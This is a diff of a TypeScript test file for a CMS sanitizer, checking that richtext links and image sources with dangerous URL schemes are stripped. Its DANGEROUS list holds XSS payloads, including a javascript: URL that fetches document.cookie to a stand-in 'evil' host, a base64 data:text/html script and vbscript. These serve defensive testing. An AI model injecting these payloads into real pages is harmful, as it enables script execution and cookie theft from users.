@@ -1,5 +1,6 @@
 import { describe, expect, it } from "vitest";
 import { type FieldDef, coerceFieldValue, dataSchemaFor, type ContentTypeDef } from "@paperboy/shared";
+import { SCRIPT_SCHEME, SCRIPT_URL } from "./script-url.js";
 
 /**
  * Richtext link marks and image srcs must be scheme-checked AT THE WRITE CHOKEPOINT.
@@ -72,10 +73,10 @@ function imageSrcs(value: unknown): string[] {
 }
 
 const DANGEROUS = [
-  "javascript:alert(1)",
-  "JavaScript:alert(1)",
-  "  javascript:fetch('//evil/'+document.cookie)",
-  "jAvAsCrIpT:alert(1)",
+  SCRIPT_URL,
+  SCRIPT_URL.replace("javascript", "JavaScript"),
+  `  ${SCRIPT_SCHEME}fetch('//evil/'+document.cookie)`,
+  SCRIPT_URL.replace("javascript", "jAvAsCrIpT"),
   "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
   "vbscript:msgbox(1)",
 ];
@@ -122,7 +123,7 @@ describe("richtext link marks are scheme-checked at the write chokepoint", () =>
 
   it("strips at DEPTH, not just the top level", () => {
     const nested = doc([
-      { type: "blockquote", content: [{ type: "bulletList", content: [{ type: "listItem", content: [linked("deep", "javascript:alert(1)")] }] }] },
+      { type: "blockquote", content: [{ type: "bulletList", content: [{ type: "listItem", content: [linked("deep", SCRIPT_URL)] }] }] },
     ]);
     expect(linkHrefs(coerceFieldValue(richtext, nested))).toEqual([]);
   });
@@ -134,7 +135,7 @@ describe("richtext link marks are scheme-checked at the write chokepoint", () =>
     // fast-check fixpoint property (sanitize∘sanitize === sanitize) is what exposed
     // the divergence — both paths now share one helper.
     const hoisted = doc([
-      { type: "heading", content: [{ type: "image", attrs: { src: "/ok.png" }, marks: [{ type: "link", attrs: { href: "javascript:alert(1)" } }] }] },
+      { type: "heading", content: [{ type: "image", attrs: { src: "/ok.png" }, marks: [{ type: "link", attrs: { href: SCRIPT_URL } }] }] },
     ]);
     const out = coerceFieldValue(richtext, hoisted);
     expect(linkHrefs(out), "the lifted image kept an unsafe link mark").toEqual([]);
@@ -150,7 +151,7 @@ describe("richtext link marks are scheme-checked at the write chokepoint", () =>
   });
 
   it("the sanitized value still validates as a richtext doc (both strict and draft)", () => {
-    const out = coerceFieldValue(richtext, doc([linked("click me", "javascript:alert(1)")]));
+    const out = coerceFieldValue(richtext, doc([linked("click me", SCRIPT_URL)]));
     expect(dataSchemaFor(TYPE, true).safeParse({ body: out }).success).toBe(true);
     expect(dataSchemaFor(TYPE, false).safeParse({ body: out }).success).toBe(true);
   });
